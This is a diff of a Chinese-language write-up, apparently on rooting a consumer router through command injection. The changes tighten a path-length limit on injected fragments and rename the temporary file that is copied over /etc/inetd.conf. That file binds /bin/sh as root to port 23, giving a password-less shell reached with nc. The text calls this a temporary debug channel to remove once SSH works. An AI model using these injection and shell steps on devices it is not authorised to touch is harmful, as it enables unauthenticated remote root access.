@@ -180,17 +180,19 @@ sh /tmp/x                               # 执行
 空格碎片：`echo -n A B>/tmp/0`（文件得 `"A B"`，`A` 与 `B` 各一个非数字字符），随后 `cat /tmp/0>>/tmp/x`。
 全部注入命令都 ≤18 字符，脚本长度无上限。
 
+目标路径本身也要占字符：最宽的一条是 `echo -n FF>>` 加路径，所以路径最多 6 字符（`/tmp/x` 正好用满），超过就在本地直接报错，不会写出半截文件。
+
 ### 5. 拿临时 shell：inetd（调试用）
 
 裸 `telnetd` 会因 `nvram get telnet_en`/`bdata get telnet_en` 检查秒退；`set_telnet` 又被 `apps.telnet` 特性开关挡住。改用 inetd（不检查该项）：
 
 ```sh
 # 脚本内容（碎片法写入）
-cp /tmp/ii /etc/inetd.conf
+cp /tmp/i /etc/inetd.conf
 inetd
 ```
 
-`/tmp/ii` = `23 stream tcp nowait root /bin/sh sh`（inetd 自 daemonize，不卡调用方）。之后 `nc <ip> 23` → 免密 root shell。**它只当调试通道——重启即消失，也不要写进持久化；第 7 步确认 SSH 可用后要关掉它。**
+`/tmp/i` = `23 stream tcp nowait root /bin/sh sh`（inetd 自 daemonize，不卡调用方）。之后 `nc <ip> 23` → 免密 root shell。**它只当调试通道——重启即消失，也不要写进持久化；第 7 步确认 SSH 可用后要关掉它。**
 
 ### 6. SSH：仅密钥的 dropbear
 
